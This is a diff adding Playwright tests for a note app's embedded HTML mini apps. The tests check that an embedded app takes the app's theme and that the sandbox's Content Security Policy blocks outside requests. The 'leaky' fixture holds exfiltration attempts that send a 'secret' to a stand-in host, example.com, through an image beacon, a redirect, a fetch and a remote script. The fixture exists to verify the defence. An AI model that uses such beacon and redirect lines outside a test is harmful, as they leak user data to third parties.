@@ -1,4 +1,4 @@
-import { readFile } from "node:fs/promises";
+import { readFile, writeFile } from "node:fs/promises";
 import { join } from "node:path";
 import type { Page } from "@playwright/test";
 import { editor, openApp } from "../support/app";
@@ -184,5 +184,93 @@ test("an artifact turns between inline and a link card, and the file follows", a
     await expect
       .poll(file)
       .toContain("\n[Watering schedule](Sketches/schedule.html)");
+  });
+});
+
+const tracker = `<!doctype html>
+<style>
+  :root { color-scheme: dark }
+  body { margin: 0; padding: 16px; background: var(--paper); color: var(--ink); font: 14px/1.5 var(--sans) }
+  button { padding: 6px 12px; border: 0; border-radius: 6px; background: var(--hover); color: inherit; font: 500 13px var(--sans) }
+</style>
+<p>Watered <output>0</output> times.</p>
+<button>Water</button>
+<script>
+  document.querySelector("button").onclick = () => { const count = document.querySelector("output"); count.value = Number(count.value) + 1 };
+</script>`;
+
+test("a mini app wears the app's colours and type, and runs", async ({
+  page,
+  app,
+}) => {
+  await writeFile(join(app.folder, "Sketches", "tracker.html"), tracker);
+  await writeFile(
+    join(app.folder, "Sketches.md"),
+    "![Tracker](Sketches/tracker.html)\n",
+  );
+  await openApp(page, "/Sketches");
+  const inside = editor(page).frameLocator('iframe[title="Tracker"]');
+  await inside.getByRole("button", { name: "Water" }).click();
+  await expect(inside.locator("output")).toHaveText("1");
+  const look = await inside.locator("body").evaluate(async (body) => {
+    const { backgroundColor, color } = getComputedStyle(body);
+    const faces = await document.fonts.load("500 13px Inter");
+    return { backgroundColor, color, inter: faces.map((face) => face.status) };
+  });
+  expect(look).toEqual({
+    backgroundColor: "rgb(12, 12, 12)",
+    color: "rgb(236, 236, 236)",
+    inter: ["loaded"],
+  });
+});
+
+const leaky = `<!doctype html>
+<p>Waiting</p>
+<img alt="North bed" src="north.png">
+<button>Leave</button>
+<script>
+  const refused = [];
+  addEventListener("securitypolicyviolation", (event) => {
+    refused.push(event.effectiveDirective);
+    document.querySelector("p").textContent = refused.sort().join(" ");
+  });
+  document.querySelector("button").onclick = () => {
+    location.href = "https://example.com/away?note=secret";
+  };
+  new Image().src = "https://example.com/pixel.png?note=secret";
+  fetch("https://example.com/collect").catch(() => undefined);
+</script>
+<script src="https://example.com/library.js"></script>`;
+
+test.describe("a mini app that tries to reach out", () => {
+  test.use({
+    allowedErrors: [/Content Security Policy/],
+  });
+
+  test("reaches files beside it, and no other site", async ({ page, app }) => {
+    const asked = await fakeExampleCom(page);
+    await writeFile(join(app.folder, "Sketches", "leaky.html"), leaky);
+    await writeFile(
+      join(app.folder, "Sketches.md"),
+      "![Leaky](Sketches/leaky.html)\n",
+    );
+    await openApp(page, "/Sketches");
+    const inside = editor(page).frameLocator('iframe[title="Leaky"]');
+    await expect(inside.locator("p")).toHaveText(
+      "connect-src img-src script-src-elem",
+    );
+    await expect
+      .poll(() =>
+        inside
+          .getByRole("img", { name: "North bed" })
+          .evaluate((image: HTMLImageElement) => image.naturalWidth),
+      )
+      .toBeGreaterThan(0);
+    const refusedLeaving = page.waitForEvent("console", (message) =>
+      message.text().includes("frame-src"),
+    );
+    await inside.getByRole("button", { name: "Leave" }).click();
+    await refusedLeaving;
+    expect(asked).toEqual([]);
   });
 });
